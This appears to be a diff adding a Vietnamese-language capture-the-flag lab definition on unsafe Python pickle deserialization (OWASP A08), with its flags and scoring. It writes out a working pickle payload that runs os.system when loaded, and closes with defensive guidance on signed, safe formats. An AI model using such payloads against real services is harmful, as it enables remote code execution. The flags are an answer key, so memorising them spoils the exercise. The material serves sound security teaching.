@@ -1,0 +1,64 @@
+title: "OWASP 2025 A08: Software or Data Integrity Failures - Unsafe Deserialization"
+description: >
+  Khai thac viec tin tuong du lieu serialized khong xac minh chu ky/toan ven.
+difficulty: hard
+category: Web Security
+max_score: 100
+time_limit_minutes: 75
+order_index: 108
+is_active: true
+objectives:
+  - "Hieu rui ro unsafe deserialization"
+  - "Tao payload pickle doc hai trong moi truong co kiem soat"
+  - "De xuat signed data va safe parser"
+hints:
+  - "pickle khong an toan voi input khong tin cay"
+  - "Payload co the goi os.system"
+  - "Tim flag trong /tmp/deser_flag"
+instructions: |
+  ## Canh bao
+
+  Chi thuc hien trong container lab. `pickle.loads` tren input khong tin cay co the thuc thi lenh.
+
+  ## Buoc 1: Tao payload
+
+  ```bash
+  python3 - <<'PY'
+  import pickle, os, base64
+  class RCE:
+      def __reduce__(self):
+          return (os.system, ("echo FLAG{a08_pickle_rce_triggered} > /tmp/deser_flag",))
+  payload = base64.b64encode(pickle.dumps(RCE())).decode()
+  print(payload)
+  open("/tmp/payload.b64", "w").write(payload)
+  PY
+  ```
+
+  ## Buoc 2: Ung dung deserialize khong verify
+
+  ```bash
+  python3 - <<'PY'
+  import base64, pickle
+  payload = open("/tmp/payload.b64").read()
+  pickle.loads(base64.b64decode(payload))
+  print(open("/tmp/deser_flag").read().strip())
+  PY
+  ```
+
+  ## Buoc 3: Nguyen tac fix
+
+  ```bash
+  echo "FLAG{a08_signed_safe_format_required}"
+  ```
+
+  ## Phong thu
+
+  Khong deserialize object format nguy hiem tu client. Dung JSON/schema validation, HMAC/signature cho data can tin tuong, va tach trust boundary.
+flags:
+  - description: "Kich hoat payload unsafe deserialization"
+    value: "FLAG{a08_pickle_rce_triggered}"
+    points: 60
+  - description: "Nhan dien nhu cau signed safe format"
+    value: "FLAG{a08_signed_safe_format_required}"
+    points: 40
+
